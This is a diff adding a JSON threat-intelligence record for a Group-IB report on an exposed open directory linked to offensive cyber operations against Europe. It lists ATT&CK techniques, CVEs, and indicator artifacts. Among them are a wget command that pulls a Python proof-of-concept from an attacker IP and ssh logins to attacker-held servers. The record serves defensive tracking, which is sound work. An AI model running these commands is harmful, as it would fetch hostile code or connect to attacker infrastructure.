@@ -1,0 +1,90 @@
+{
+ "id": "2026-11-11-group-ib-inside-the-server-14-months-of-offensive-cyber-operations",
+ "source": "group-ib",
+ "sourceName": "Group-IB",
+ "title": "Inside The Server: 14 Months of Offensive Cyber Operations Targeting Europe",
+ "url": "https://www.group-ib.com/blog/offensive-cyber-operations-europe/",
+ "published": "2026-11-11",
+ "summary": "Group-IB Observed an open directory exposed to the internet containing what appears to be files related to offensive cyber operations targeting Europe. Since we did not obtain all the files from the opendir, we were not able to attribute this activity to a certain threat actor, hence we call for public threat intelligence collaboration to move this research forward.",
+ "techniques": [
+  "T1595.001",
+  "T1595.002",
+  "T1583.003",
+  "T1588.002",
+  "T1588.005",
+  "T1588.007",
+  "T1190",
+  "T1133",
+  "T1078",
+  "T1078.004",
+  "T1059.008",
+  "T1047",
+  "T1136.001",
+  "T1505.003",
+  "T1550.002",
+  "T1003.002",
+  "T1003.004",
+  "T1557.001",
+  "T1555.003",
+  "T1552.001",
+  "T1110.001",
+  "T1021.002",
+  "T1021.006",
+  "T1572",
+  "T1567"
+ ],
+ "cves": [
+  "CVE-2024-55591",
+  "CVE-2017-7921",
+  "CVE-2025-49113",
+  "CVE-2019-6693",
+  "CVE-2025-24071",
+  "CVE-2022-1040",
+  "CVE-2022-36883",
+  "CVE-2022-47986",
+  "CVE-2023-46747",
+  "CVE-2024-4577",
+  "CVE-2025-25257",
+  "CVE-2025-31324",
+  "CVE-2025-48703",
+  "CVE-2025-48827"
+ ],
+ "queries": [],
+ "artifacts": [
+  {
+   "kind": "command",
+   "platform": "linux",
+   "raw": "wget http://129.146.87.174:18080/hJCdxq/popoc.py",
+   "program": "wget",
+   "section": "Infrastructure"
+  },
+  {
+   "kind": "command",
+   "platform": "linux",
+   "raw": "ssh root@103.28.71.82 # Netherlands, Zenex 5ive (AS209181)",
+   "program": "ssh",
+   "section": "Infrastructure"
+  },
+  {
+   "kind": "command",
+   "platform": "linux",
+   "raw": "ssh root@108.175.14.121 # US, IONOS (AS8560) — cert: all-smart.freeddns.org",
+   "program": "ssh",
+   "section": "Infrastructure"
+  },
+  {
+   "kind": "command",
+   "platform": "linux",
+   "raw": "ssh popcloud@122.155.11.107 # Thailand, CAT Telecom (AS9335) — cert: *.dltv.ac.th",
+   "program": "ssh",
+   "section": "Infrastructure"
+  },
+  {
+   "kind": "command",
+   "platform": "linux",
+   "raw": "ssh sigec@144.91.77.125 -p 1702 # France, Contabo (AS51167) — cert: sp-psdebs.education-bf.com",
+   "program": "ssh",
+   "section": "Infrastructure"
+  }
+ ]
+}
